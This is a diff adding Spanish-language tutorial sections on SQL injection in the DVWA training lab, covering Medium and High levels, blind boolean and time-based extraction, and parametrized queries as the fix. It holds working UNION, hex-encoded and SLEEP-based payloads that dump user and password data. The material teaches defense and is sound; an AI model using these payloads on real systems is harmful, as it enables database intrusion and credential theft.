@@ -438,6 +438,126 @@ canales separados, así el input nunca se interpreta como SQL.
     respuesta, tu dato se está leyendo como código, no como texto. Esa es la
     confirmación.
 
+<div style="height: 360px"></div>
+
+??? example "Las defensas que fallan: Medium y High"
+    DVWA no sube el filtrado nivel a nivel. Cada nivel muestra una defensa
+    distinta, y casi todas son incompletas.
+
+    **Medium.** El formulario pasa a un desplegable (1-5) y el `id` viaja por
+    POST. El servidor escapa las comillas con `mysqli_real_escape_string`, pero
+    inserta el `id` en la consulta **sin comillas**:
+
+    ```sql
+    SELECT first_name, last_name FROM users WHERE user_id = $id;
+    ```
+
+    El desplegable es validación de cliente: se salta forjando la petición con
+    Burp. Y como el `id` va sin comillas, inyectas en contexto numérico sin
+    necesitar `'`:
+
+    ```
+    id=1 OR 1=1
+    id=0 UNION SELECT user, password FROM users
+    ```
+
+    Donde normalmente usarías una comilla (filtrar por un nombre) usas
+    hexadecimal, que no lleva comillas y el escape no toca. `'dvwa'` se escribe
+    `0x64767761`:
+
+    ```
+    id=0 UNION SELECT table_name, NULL FROM information_schema.tables WHERE table_schema=0x64767761
+    ```
+
+    **High.** El `id` se teclea en una ventana aparte y se guarda en la sesión; el
+    resultado aparece en otra página. No es un filtro de entrada, es una molestia
+    para los escáneres automáticos: el input y la salida van en peticiones
+    distintas. La consulta vuelve a usar comillas y no escapa, así que inyectas
+    como en Low. Un `LIMIT 1` al final intenta limitar la salida, y el `-- -` lo
+    comenta:
+
+    ```
+    0' UNION SELECT user, password FROM users -- -
+    ```
+
+<div style="height: 360px"></div>
+
+??? example "SQLi a ciegas en DVWA"
+    Módulo "SQL Injection (Blind)", nivel Low. La página no muestra datos ni
+    errores, solo "User ID exists" o "User ID is MISSING". Es un oráculo de sí/no.
+
+    **Oráculo.** Una condición verdadera da "exists"; una falsa, "missing":
+
+    ```
+    1' AND 1=1 -- -    User ID exists      (sí)
+    1' AND 1=2 -- -    User ID is MISSING  (no)
+    ```
+
+    Si las dos respuestas difieren, puedes preguntar por los datos. "exists" es la
+    respuesta afirmativa, no el dato impreso.
+
+    **Extraer.** Preguntas por el dato con condiciones. Para no tantear letra a
+    letra, comparas y haces búsqueda binaria, unas 7 preguntas por carácter:
+
+    ```
+    1' AND LENGTH(database())=4 -- -              ¿mide 4?  (exists: sí)
+    1' AND SUBSTRING(database(),1,1)>'m' -- -     ¿la 1ª letra pasa de la m?
+    1' AND SUBSTRING(database(),1,1)='d' -- -     ¿es 'd'?  (exists: sí)
+    ```
+
+    **Por tiempo.** Si el mensaje no cambia, el retardo es la señal:
+
+    ```
+    1' AND IF(SUBSTRING(database(),1,1)='d', SLEEP(3), 0) -- -
+    ```
+
+    Si la respuesta tarda 3 segundos, la condición era verdadera.
+
+    A mano, un hash son cientos de peticiones. En la práctica lo automatiza
+    **sqlmap**, que lanza estas mismas preguntas miles por minuto.
+
+<div style="height: 360px"></div>
+
+??? example "La defensa: consultas parametrizadas"
+    Nivel Impossible. El arreglo no es filtrar mejor, es dejar de concatenar. La
+    consulta se prepara con un hueco y el valor se enlaza aparte:
+
+    ```php
+    $data = $db->prepare('SELECT first_name, last_name FROM users WHERE user_id = (:id) LIMIT 1;');
+    $data->bindParam(':id', $id, PDO::PARAM_INT);
+    ```
+
+    El motor recibe primero la consulta con el hueco (`:id`) y fija su estructura.
+    El valor llega después, por un canal separado, como dato puro. Por más
+    comillas o `UNION` que lleve, ya no cambia la consulta: llega tarde.
+
+    El mismo payload, dos tratos:
+
+    ```sql
+    -- Concatenado (Low/High): el payload se vuelve SQL y vuelca la tabla
+    SELECT first_name, last_name FROM users
+      WHERE user_id = '0' UNION SELECT user,password FROM users -- -'
+    ```
+
+    ```sql
+    -- Parametrizado: el payload entra como valor, no como SQL
+    SELECT first_name, last_name FROM users WHERE user_id = ?
+    -- con  ? = 0' UNION SELECT user,password FROM users -- -
+    ```
+
+    El concatenado devuelve los cinco usuarios; el parametrizado, ninguno.
+    Impossible además valida con `is_numeric($id)`. La regla: no sanees la
+    concatenación, elimínala.
+
+<div style="height: 360px"></div>
+
+Más allá del lab, la inyección tiene variantes que no aparecen aquí: **second-order**
+(el payload se guarda y se dispara en otra consulta más tarde), **out-of-band** (los
+datos salen por un canal aparte, como DNS, cuando no hay respuesta útil), **stacked
+queries** (encadenar varias sentencias) y hasta ejecución de comandos en el servidor.
+La causa y el arreglo no cambian: datos mezclados con código, y consultas
+parametrizadas.
+
 ## 5 · XSS
 
 El input se **refleja en el HTML/JS** y se ejecuta en el navegador de **otra
